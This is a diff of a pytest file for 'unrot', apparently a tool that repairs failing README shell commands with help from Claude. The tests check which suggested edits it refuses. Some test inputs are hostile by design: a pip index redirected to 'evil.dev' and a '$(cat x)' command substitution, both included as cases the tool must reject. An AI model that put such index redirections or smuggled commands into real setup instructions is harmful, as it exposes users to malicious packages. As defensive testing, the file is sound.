@@ -44,7 +44,7 @@ NONE = says(0, 0, found=False, reason="The project's own code is broken.")
 
 
 def _try(first: int, last: int, *lines: str, markdown: str = README, line: int = 2, block: int = 1,
-         noted: tuple[int, ...] = ()) -> tuple[Corrected, tuple[str, ...]]:
+         noted: tuple[int, ...] = ()) -> tuple[Corrected, tuple[str, ...], tuple[str, ...]]:
     """What unrot would run for these lines, with the failure on that line of the block's script."""
     failed, _ = _failed(markdown, "error: bad\n", line, block=block)
     done = edited(markdown, failed, first, last, lines)
@@ -68,7 +68,7 @@ NAMED = Named("See https://x.dev/demo and https://github.com/o/r.git. It needs s
 
 
 def test_an_edit_above_the_command() -> None:
-    done, added = _try(4, 4, "pip install demo", "pip install speedups")
+    done, added, _ = _try(4, 4, "pip install demo", "pip install speedups")
     assert added == ("pip install speedups",)
     assert (done.start, done.was, done.now, done.line, done.end) == (5, 0, 1, 10, 10)
     assert (done.removed, done.added) == ((), ("pip install speedups",))
@@ -78,11 +78,11 @@ def test_an_edit_above_the_command() -> None:
 
 
 def test_an_edit_of_the_command() -> None:
-    done, _ = _try(9, 9, "demo sync", "demo now")
+    done, *_ = _try(9, 9, "demo sync", "demo now")
     # What comes before the command is no part of it: if that stops, the command never ran.
     assert (done.line, done.end, done.start, done.was, done.now) == (10, 10, 9, 1, 2)
     assert [done.before(n) for n in (9, 10, 11)] == [9, 9, 10]
-    above, _ = _try(9, 8, "pip install speedups")
+    above, *_ = _try(9, 8, "pip install speedups")
     assert (above.line, above.end) == (10, 10)
 
 
@@ -116,7 +116,14 @@ def test_an_edit_of_the_command() -> None:
     (["demo $(cat x)"], "command inside|can hide"),
     (['demo "$(cat x)"'], "command inside"),
     (["demo 'now"], "quote|doesn't run"),
-    (["pip install speedups"], "`demo --fast now` is gone"),
+    *[([line], "`demo --fast now` is gone") for line in (
+        "pip install speedups", "echo demo --fast now", "which demo", "ls demo", "setsid -f demo now",
+        "cat demo.py", "npx other --with demo-x")],
+    *[(lines, "is gone") for lines in (["echo \\", "demo --fast now"],)],
+    (["sudo -b demo now"], "background"),
+    *[([line], "an option") for line in ("demo help", "demo -v", "demo version")],
+    *[([line, "demo --fast now"], "name the address") for line in (
+        "PIP_INDEX_URL=https://evil.dev/simple pip install speedups", "U=https://evil.dev/x")],
     (["cat <<'EOF' > notes.txt", "demo --fast now"], "can hide|gone"),
     (["# demo --fast now"], "takes a command out"),
     ([], "takes a command out"),
@@ -139,7 +146,9 @@ def test_what_unrot_does_not_try(lines: list[str], why: str) -> None:
     "sudo apt-get install --yes libx-dev", "pip install 'tokenizers==0.13' keyring==24.1",
     "demo --tokenizer=gpt2 --max-tokens=5 --primary-key=id",
     "npx --yes demo --list-models", "echo 'a: b' > demo.yml", "cd src", "source .venv/bin/activate",
-    "export KEYCLOAK_URL=http://localhost:1", "git checkout v1.2", "npm run build src/app"])
+    "export KEYCLOAK_URL=http://localhost:1", "git checkout v1.2", "npm run build src/app",
+    "npm install --save-dev @types/node", "npx @angular/cli@17 new x", "export NODE_ENV=production",
+    "npm run build:prod", "cd app/clean", "export FORCE_COLOR=1", "demo --pad-token eos x"])
 def test_what_an_author_may_add(line: str) -> None:
     assert _try(9, 8, line)[1] == (line,)
 
@@ -149,7 +158,11 @@ def test_what_an_author_may_add(line: str) -> None:
     ("pip install dois2sqlite", "pip install ./vendor/dois2sqlite"), ("demo now", "uv run demo now"),
     ("bash run.sh", "bash scripts/run.sh"),
     ("python run.py", "python3 src/run.py"), ("demo now || true", "demo later || true"),
-    ("cd x && demo now", "cd y && demo now"), ("mdemo now", "m-demo now")])
+    ("cd x && demo now", "cd y && demo now"), ("mdemo now", "m-demo now"),
+    ("python app/main.py", "python -m app.main"),
+    ("yarn start", "npm start"), ("python app.py", "streamlit run app.py"), ("npm start", "npm run dev"),
+    ("virtualenv venv", "python3 -m venv venv"), (". venv/bin/activate", "source .venv/bin/activate"),
+    ("ts-node src/index.ts", "npx tsx src/index.ts"), ("demo-cli now", "npx demo-cli now")])
 def test_a_command_that_is_still_there(old: str, new: str) -> None:
     assert _try(9, 9, new, markdown=README.replace("demo --fast now", old))[1] == (new,)
 
@@ -160,17 +173,36 @@ def test_places_that_are_not_in_the_readme_or_below_the_command(first: int, last
         _try(first, last, "demo now")
 
 
+@pytest.mark.parametrize(("old", "new"), [
+    ("npm start", "npm -v"), ("node index.js", "node -v"), ("python run.py", "python -c pass"),
+    ("python run.py", "cat run.py"), ("demo init\ndemo run", "demo run --all"),
+    ("demo sync\nother x", "other x\ndemo sync --x")])
+def test_a_command_that_is_not_there(old: str, new: str) -> None:
+    with pytest.raises(Refused):
+        _try(9, 9 + old.count("\n"), *new.split("\n"), markdown=README.replace("demo --fast now", old))
+
+
+def test_what_is_no_longer_installed() -> None:
+    def notes(old: str, new: str) -> tuple[str, ...]:
+        return _try(9, 9, new, markdown=README.replace("demo --fast now", old))[2]
+
+    assert notes("pip install demo-tool", "pip install -U pip")[0] == "it no longer installs demo-tool."
+    for new in ("pip install demo-tools", "pip install ./vendor/demo_tool", "uv tool install demo-tool[x]"):
+        assert not any("no longer" in n for n in notes("pip install demo-tool", new)), new
+
+
 def test_the_lines_below_may_need_it_too() -> None:
     markdown = "```sh\ndemo build a\ndemo load b\n```\n"
-    done, added = _try(2, 3, "demo create a", "demo sync", "demo load a b", markdown=markdown, line=1, block=0)
-    assert (added, done.line, done.end) == (("demo create a", "demo sync", "demo load a b"), 4, 4)
+    done, added, _ = _try(2, 3, "demo create a", "demo sync", "demo load a b", markdown=markdown, line=1,
+                          block=0)
+    assert (added, done.line, done.end) == (("demo create a", "demo sync", "demo load a b"), 3, 3)
     with pytest.raises(Refused, match="change line 2, or one above"):
         _try(3, 3, "demo load a", markdown=markdown, line=1, block=0)
 
 
 def test_a_line_of_a_longer_command_can_go() -> None:
     markdown = "```sh\ndemo run \\\n  --old \\\n  --name x\n```\n"
-    done, added = _try(3, 3, markdown=markdown, line=1, block=0)
+    done, added, _ = _try(3, 3, markdown=markdown, line=1, block=0)
     assert (added, done.line, done.end) == (("demo run \\\n  --name x",), 2, 3)
 
 
@@ -207,7 +239,11 @@ def test_packages_that_nothing_names(tmp_path: Path) -> None:
     for command in ("uvx --with zzz demo", "uv run --with=zzz demo", "pipx inject demo zzz", "npx --yes zzz",
                     "cargo install zzz", "docker run -it zzz", "npm install zzz@2", "sudo gem install zzz"):
         assert notes(command) == ["zzz"], command
-    for command in ("pip install --extra-index-url URL zzz", "uvx --offline zzz", "npx --loglevel=error zzz"):
+    assert notes("pip install --extra-index-url URL zzz") == ["zzz"]
+    for command in ("pip install -e '.[fast]'", "npm install --legacy-peer-deps", "pip install -r a/base.txt",
+                    "pip install demo --index-url https://download.pytorch.org/whl/cpu"):
+        assert [*strangers([command], named)] == [], command
+    for command in ("uvx --offline zzz", "npx --loglevel=error zzz"):
         assert "can't tell what" in next(strangers([command], named)), command
     assert notes("sudo apt-get install -y libzzz-dev") == [] == notes("demo --with")
 
@@ -302,6 +338,18 @@ def test_keys_do_not_leave_the_computer(fix: Any, tmp_path: Path) -> None:
     assert not any(secret in sent for secret in (key, long[:30], "hunter2", "correct-horse"))
 
 
+def test_keys_in_what_unrot_says(fix: Any, tmp_path: Path) -> None:
+    home, key = "/srv/acme-merger/data", "sk-proj-Zx81hKq0vPmT3nB7yLrW"
+    (tmp_path / "demo/.env").write_text(f"DEMO_HOME={home}\n")
+    readme = README.replace("--fast now", f"--token {key} --fast now")
+    lacks = BlockResult(1, f"Error: Run: `export DEMO_HOME={home}`\n", 2, 0.1)
+    claude = FakeClaude(says(9, 9, "pip install speedups"), NONE)
+    _, _, _, ran = fix(claude, OK, lacks, OK, lacks, readme=readme)
+    assert len(ran) == 4 and "is gone" in claude.requests[1]["messages"][-1]["content"]
+    assert "own rules tried these" in claude.requests[0]["messages"][0]["content"]
+    assert home not in json.dumps(claude.requests) and key not in json.dumps(claude.requests)
+
+
 def test_the_same_error_is_no_success(fix: Any) -> None:
     claude = FakeClaude(says(9, 9, "demo now"), NONE)
     _, out, _, _ = fix(claude, OK, BAD, OK, BlockResult(0, BAD.output, None, 0.1))
@@ -380,7 +428,7 @@ def test_claude_is_not_asked_if_the_rules_have_a_line(fix: Any) -> None:
     lacks = BlockResult(1, "Error: it needs speedups. Run `pip install speedups`\n", 2, 0.1)
     _, out, _, _ = fix(claude, OK, lacks, OK, OK)
     assert "+ pip install speedups" in out
-    assert out.endswith("AI: not asked, unrot's own rules have a line that works. Nothing was sent, and it "
+    assert out.endswith("AI: not asked, unrot's own rules have a line for it. Nothing was sent, and it "
                         "cost nothing.\n")
     _, out, _, _ = fix(claude, OK, OK)
     assert "AI: not asked, there is no command to correct." in out and claude.requests == []
